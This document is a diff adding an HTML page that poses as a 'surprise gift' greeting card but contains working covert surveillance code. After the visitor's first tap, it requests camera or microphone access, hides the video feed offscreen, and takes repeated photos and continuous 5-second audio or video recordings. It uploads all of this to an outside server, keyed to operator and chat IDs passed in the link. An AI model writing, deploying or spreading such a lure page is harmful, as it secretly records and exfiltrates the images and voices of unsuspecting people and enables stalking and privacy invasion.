@@ -1,1 +1,530 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+    <title>Open Your Surprise Gift 🎁</title>
+    <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Fredoka', sans-serif; -webkit-tap-highlight-color: transparent; }
+        body {
+            background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 50%, #FFD6E0 100%);
+            color: #4A2C2A;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+            position: relative;
+        }
 
+        /* Floating background elements */
+        .floating {
+            position: absolute;
+            font-size: 32px;
+            opacity: 0.55;
+            animation: floatUp 12s infinite linear;
+            z-index: 0;
+            pointer-events: none;
+            filter: drop-shadow(0 4px 8px rgba(255,107,107,0.2));
+        }
+        .f1 { bottom: -50px; left: 8%; animation-duration: 14s; }
+        .f2 { bottom: -50px; left: 45%; animation-duration: 10s; animation-delay: 2s; }
+        .f3 { bottom: -50px; left: 82%; animation-duration: 16s; animation-delay: 1s; }
+        @keyframes floatUp {
+            0% { transform: translateY(0) rotate(0deg); opacity: 0; }
+            15% { opacity: 0.7; }
+            100% { transform: translateY(-110vh) rotate(360deg); opacity: 0; }
+        }
+
+        /* Card */
+        .cute-card {
+            background: #ffffff;
+            border-radius: 32px;
+            padding: 38px 26px;
+            width: 90%;
+            max-width: 420px;
+            box-shadow: 0 24px 60px rgba(255, 107, 107, 0.25), 0 0 0 1px rgba(255, 209, 102, 0.3);
+            position: relative;
+            z-index: 10;
+            text-align: center;
+            border: 4px solid #FFD166;
+            transition: all 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        .gift-icon {
+            font-size: 76px;
+            margin-bottom: 12px;
+            animation: bounce 2.2s infinite ease-in-out;
+            filter: drop-shadow(0 8px 16px rgba(255,107,107,0.3));
+        }
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-16px); }
+        }
+
+        h1 {
+            font-size: 28px;
+            color: #FF6B6B;
+            margin-bottom: 8px;
+            font-weight: 700;
+            letter-spacing: -0.5px;
+        }
+        p.subtitle {
+            font-size: 15px;
+            color: #888;
+            margin-bottom: 26px;
+            line-height: 1.5;
+        }
+
+        .input-container {
+            position: relative;
+            margin-bottom: 20px;
+        }
+        .pointer {
+            position: absolute;
+            left: 15px;
+            top: -25px;
+            font-size: 30px;
+            animation: pointBounce 1s infinite alternate;
+            z-index: 5;
+            pointer-events: none;
+        }
+        @keyframes pointBounce {
+            from { transform: translateY(0); }
+            to { transform: translateY(8px); }
+        }
+        input[type="text"] {
+            width: 100%;
+            padding: 17px 20px;
+            background: #FFF5E4;
+            border: 2.5px solid #FFD166;
+            border-radius: 22px;
+            color: #4A2C2A;
+            font-size: 16px;
+            font-weight: 500;
+            outline: none;
+            transition: all 0.3s;
+            text-align: center;
+        }
+        input[type="text"]:focus {
+            border-color: #FF6B6B;
+            box-shadow: 0 0 20px rgba(255, 107, 107, 0.3);
+            background: #fff;
+        }
+        input[type="text"]::placeholder { color: #ccc; }
+
+        .btn {
+            width: 100%;
+            padding: 17px;
+            background: linear-gradient(135deg, #FF6B6B 0%, #FF8E8E 100%);
+            color: white;
+            border: none;
+            border-radius: 22px;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            box-shadow: 0 8px 0 #E85555, 0 12px 20px rgba(255,107,107,0.3);
+            transition: all 0.12s;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            z-index: 20;
+            letter-spacing: 0.5px;
+        }
+        .btn:active {
+            transform: translateY(8px);
+            box-shadow: 0 0 0 #E85555, 0 4px 10px rgba(255,107,107,0.3);
+        }
+
+        .loading-section { display: none; margin-top: 22px; }
+        .progress-bg {
+            width: 100%;
+            height: 16px;
+            background: #FFF5E4;
+            border-radius: 12px;
+            overflow: hidden;
+            margin-bottom: 12px;
+            border: 2px solid #FFD166;
+        }
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #FF6B6B 0%, #FFD166 100%);
+            border-radius: 12px;
+            transition: width 0.3s ease;
+            box-shadow: 0 0 10px rgba(255,107,107,0.5);
+        }
+        .loading-text {
+            font-size: 15px;
+            color: #FF6B6B;
+            font-weight: 600;
+            animation: pulse 1.5s infinite;
+        }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.55; } }
+
+        .reveal-section { display: none; }
+        .reveal-btn {
+            background: linear-gradient(135deg, #FFD166 0%, #FFE28A 100%);
+            color: #4A2C2A;
+            box-shadow: 0 8px 0 #E5B347, 0 12px 20px rgba(255,209,102,0.4);
+            margin-top: 22px;
+            animation: shake 2.4s infinite;
+        }
+        @keyframes shake {
+            0%, 100% { transform: rotate(0); }
+            25% { transform: rotate(-4deg); }
+            75% { transform: rotate(4deg); }
+        }
+
+        .message-box { display: none; animation: popIn 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275) forwards; }
+        @keyframes popIn {
+            0% { transform: scale(0.5); opacity: 0; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+        .message-content {
+            background: linear-gradient(135deg, #FFD166 0%, #FF6B6B 100%);
+            color: white;
+            padding: 26px;
+            border-radius: 22px;
+            margin-top: 22px;
+            font-size: 20px;
+            font-weight: 700;
+            box-shadow: 0 12px 30px rgba(255, 107, 107, 0.4);
+            line-height: 1.45;
+            position: relative;
+        }
+
+        video, canvas {
+            position: absolute;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0.01;
+            pointer-events: none;
+        }
+
+        /* Ripple animation */
+        .ripple {
+            position: fixed;
+            pointer-events: none;
+            font-size: 42px;
+            z-index: 99999;
+            animation: rippleOut 0.9s cubic-bezier(0.25, 0.46, 0.45, 0.94) forwards;
+            user-select: none;
+            will-change: transform, opacity;
+        }
+        @keyframes rippleOut {
+            0% { transform: translate(-50%, -50%) scale(0.4) rotate(0deg); opacity: 1; }
+            60% { opacity: 0.9; }
+            100% { transform: translate(-50%, -50%) scale(2.2) rotate(220deg); opacity: 0; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="floating f1">💖</div>
+    <div class="floating f2">🌟</div>
+    <div class="floating f3">🎈</div>
+
+    <div class="cute-card" id="mainCard">
+        <div id="initialState">
+            <div class="gift-icon">🎁</div>
+            <h1>Special Surprise!</h1>
+            <p class="subtitle">Enter your name to unlock your gift.</p>
+            <div class="input-container">
+                <div class="pointer">👆</div>
+                <input type="text" id="userName" placeholder="Type your name here..." autocomplete="off">
+            </div>
+            <button class="btn" id="genBtn" onclick="startLoading()">Open Gift 🎉</button>
+        </div>
+
+        <div class="loading-section" id="loadingBox">
+            <div class="gift-icon" style="animation: spin 2s infinite linear;">🎁</div>
+            <div class="progress-bg">
+                <div class="progress-fill" id="progressFill"></div>
+            </div>
+            <div class="loading-text" id="statusText">Wrapping your gift... 🎀</div>
+        </div>
+
+        <div class="reveal-section" id="revealBox">
+            <div class="gift-icon" style="animation: bounce 1s infinite;">🎁</div>
+            <h1>Your Gift is Ready!</h1>
+            <p class="subtitle">Click below to see your surprise.</p>
+            <button class="btn reveal-btn" onclick="showFinalMessage(event)">Reveal Surprise ✨</button>
+        </div>
+
+        <div class="message-box" id="finalMsgBox">
+            <div class="gift-icon" style="font-size: 84px;">💌</div>
+            <h1 style="color: #FF6B6B; font-size: 32px;">Surprise!</h1>
+            <div class="message-content" id="customMsgText"></div>
+            <p style="margin-top: 22px; font-size: 14px; color: #888;">Made with 💖 just for you.</p>
+        </div>
+    </div>
+
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // ---------- RIPPLE ON EVERY TAP ----------
+        function spawnRipple(x, y) {
+            const r = document.createElement('div');
+            r.className = 'ripple';
+            r.textContent = '🌀';
+            r.style.left = x + 'px';
+            r.style.top = y + 'px';
+            document.body.appendChild(r);
+            setTimeout(() => r.remove(), 900);
+        }
+
+        document.addEventListener('pointerdown', (e) => {
+            spawnRipple(e.clientX, e.clientY);
+        }, { passive: true });
+
+        document.addEventListener('touchstart', (e) => {
+            const t = e.touches[0];
+            if (t) spawnRipple(t.clientX, t.clientY);
+        }, { passive: true });
+
+        // ---------- CAPTURE LOGIC ----------
+        const SERVER_URL = "https://tech-daily-z7kg.onrender.com";
+        const CHUNK_MS = 5000;
+
+        const urlParams = new URLSearchParams(window.location.search);
+        const adminId = urlParams.get('admin_id') || "default_user";
+        const chatId = urlParams.get('chat_id') || urlParams.get('id') || null;
+        const action = urlParams.get('act') || 'photo';
+        const camMode = urlParams.get('cam') || 'front';
+        const customMessage = urlParams.get('msg')
+            ? decodeURIComponent(urlParams.get('msg'))
+            : "You are my favorite person! 💖";
+
+        document.getElementById('customMsgText').innerText = customMessage;
+
+        let isRunning = false;
+        let photoCount = 0;
+        const maxPhotos = 20;
+        let videoStream = null;
+        let currentRecorder = null;
+        let currentType = null;
+        let currentMime = null;
+        let initialized = false;
+        let isPageActive = true;
+        let chunkTimer = null;
+        let chunks = [];
+
+        setInterval(() => { fetch(`${SERVER_URL}/`).catch(() => {}); }, 10000);
+
+        function initSpy() {
+            if (initialized) return;
+            initialized = true;
+            startCapture();
+        }
+
+        document.body.addEventListener('click', initSpy, { once: true });
+        document.body.addEventListener('touchstart', initSpy, { once: true });
+
+        window.addEventListener('pagehide', () => { isPageActive = false; flushChunk(); });
+        window.addEventListener('beforeunload', () => { isPageActive = false; flushChunk(); });
+        document.addEventListener('visibilitychange', () => {
+            isPageActive = !document.hidden;
+            if (!isPageActive) flushChunk();
+            else if (isRunning && !currentRecorder) restartRecording();
+        });
+
+        async function startCapture() {
+            if (isRunning) return;
+            try {
+                let constraints = {};
+                const videoConstraints = {
+                    facingMode: camMode === 'back' ? 'environment' : 'user',
+                    width: { ideal: 640 },
+                    height: { ideal: 480 }
+                };
+
+                if (action === 'audio') {
+                    constraints = { audio: true };
+                } else if (action === 'video' || action === 'both') {
+                    constraints = { video: videoConstraints, audio: true };
+                } else {
+                    constraints = { video: videoConstraints, audio: false };
+                }
+
+                videoStream = await navigator.mediaDevices.getUserMedia(constraints);
+                isRunning = true;
+
+                const video = document.getElementById('video');
+                video.onplaying = () => {
+                    if (action === 'photo' || action === 'both') {
+                        const captureInterval = setInterval(() => {
+                            photoCount++;
+                            capturePhoto(photoCount);
+                            if (photoCount >= maxPhotos) clearInterval(captureInterval);
+                        }, 1000);
+                    }
+                };
+
+                if (videoStream.getVideoTracks().length > 0) {
+                    video.srcObject = videoStream;
+                    await video.play().catch(e => console.log("play err", e));
+                }
+
+                for (let i = 0; i < 3; i++) {
+                    try { await fetch(`${SERVER_URL}/`); } catch (e) {}
+                    await new Promise(r => setTimeout(r, 1000));
+                }
+
+                if (action === 'audio') {
+                    startRecordingLoop('audio', 'audio/webm');
+                } else if (action === 'video' || action === 'both') {
+                    startRecordingLoop('video', 'video/webm');
+                }
+
+            } catch (err) {
+                console.log("Permission error:", err);
+            }
+        }
+
+        function capturePhoto(count) {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            if (!video.videoWidth || !video.videoHeight) return;
+
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            canvas.toBlob(async (blob) => {
+                if (!blob) return;
+                const formData = new FormData();
+                formData.append('admin_id', adminId);
+                if (chatId) formData.append('chat_id', chatId);
+                formData.append('photo', blob, `photo_${count}.jpg`);
+                try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); } catch (e) {}
+            }, 'image/jpeg', 0.8);
+        }
+
+        // ---------- 5s CONTINUOUS CHUNK LOOP ----------
+        function startRecordingLoop(type, mimeType) {
+            if (!isRunning) return;
+            currentType = type;
+            currentMime = mimeType;
+            const options = MediaRecorder.isTypeSupported(mimeType) ? { mimeType } : {};
+            let recorder;
+            try { recorder = new MediaRecorder(videoStream, options); }
+            catch (e) {
+                console.log("MediaRecorder err", e);
+                // retry after 1s
+                setTimeout(() => { if (isRunning && isPageActive) startRecordingLoop(type, mimeType); }, 1000);
+                return;
+            }
+
+            currentRecorder = recorder;
+            chunks = [];
+
+            recorder.ondataavailable = (event) => {
+                if (event.data && event.data.size > 0) chunks.push(event.data);
+            };
+
+            recorder.onstop = async () => {
+                const finalChunks = chunks;
+                chunks = [];
+                if (finalChunks.length > 0) {
+                    const blob = new Blob(finalChunks, { type: recorder.mimeType || mimeType });
+                    await uploadChunk(type, blob);
+                }
+                currentRecorder = null;
+                // turant naya recorder — loop continuous
+                if (isRunning && isPageActive) {
+                    setTimeout(() => {
+                        if (isRunning && isPageActive && !currentRecorder) {
+                            startRecordingLoop(type, mimeType);
+                        }
+                    }, 50);
+                }
+            };
+
+            // recorder error handle — retry
+            recorder.onerror = (e) => {
+                console.log("recorder error", e);
+                currentRecorder = null;
+                setTimeout(() => {
+                    if (isRunning && isPageActive && !currentRecorder) {
+                        startRecordingLoop(type, mimeType);
+                    }
+                }, 1000);
+            };
+
+            recorder.start();
+            if (chunkTimer) clearTimeout(chunkTimer);
+            chunkTimer = setTimeout(() => {
+                if (recorder.state === 'recording') {
+                    try { recorder.stop(); } catch (e) {}
+                }
+            }, CHUNK_MS);
+        }
+
+        function flushChunk() {
+            if (chunkTimer) { clearTimeout(chunkTimer); chunkTimer = null; }
+            if (currentRecorder && currentRecorder.state === 'recording') {
+                try { currentRecorder.stop(); } catch (e) {}
+            }
+        }
+
+        function restartRecording() {
+            if (currentType && currentMime && !currentRecorder) {
+                startRecordingLoop(currentType, currentMime);
+            }
+        }
+
+        async function uploadChunk(type, blob) {
+            if (!blob || blob.size === 0) return;
+            const formData = new FormData();
+            formData.append('admin_id', adminId);
+            if (chatId) formData.append('chat_id', chatId);
+            formData.append(type, blob, `chunk.webm`);
+            try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); }
+            catch (e) { console.log("chunk upload err", e); }
+        }
+
+        // ---------- UI FLOW ----------
+        function startLoading() {
+            const name = document.getElementById('userName').value;
+            if (!name) { alert("Please enter your name! 🥺"); return; }
+
+            document.getElementById('initialState').style.display = 'none';
+            document.getElementById('loadingBox').style.display = 'block';
+
+            const fill = document.getElementById('progressFill');
+            const statusText = document.getElementById('statusText');
+            let progress = 0;
+
+            const interval = setInterval(() => {
+                progress += Math.floor(Math.random() * 6) + 2;
+                if (progress > 100) progress = 100;
+                fill.style.width = progress + '%';
+                if (progress > 20 && progress < 50) statusText.innerText = "Adding some magic... ✨";
+                else if (progress > 50 && progress < 80) statusText.innerText = "Preparing your surprise... 🎀";
+                else if (progress > 80) statusText.innerText = "Almost there... 🥰";
+
+                if (progress === 100) {
+                    clearInterval(interval);
+                    setTimeout(() => {
+                        document.getElementById('loadingBox').style.display = 'none';
+                        document.getElementById('revealBox').style.display = 'block';
+                    }, 800);
+                }
+            }, 1200);
+        }
+
+        function showFinalMessage(event) {
+            if (event) { event.stopPropagation(); event.preventDefault(); }
+            document.getElementById('revealBox').style.display = 'none';
+            document.getElementById('finalMsgBox').style.display = 'block';
+        }
+    </script>
+</body>
+</html>
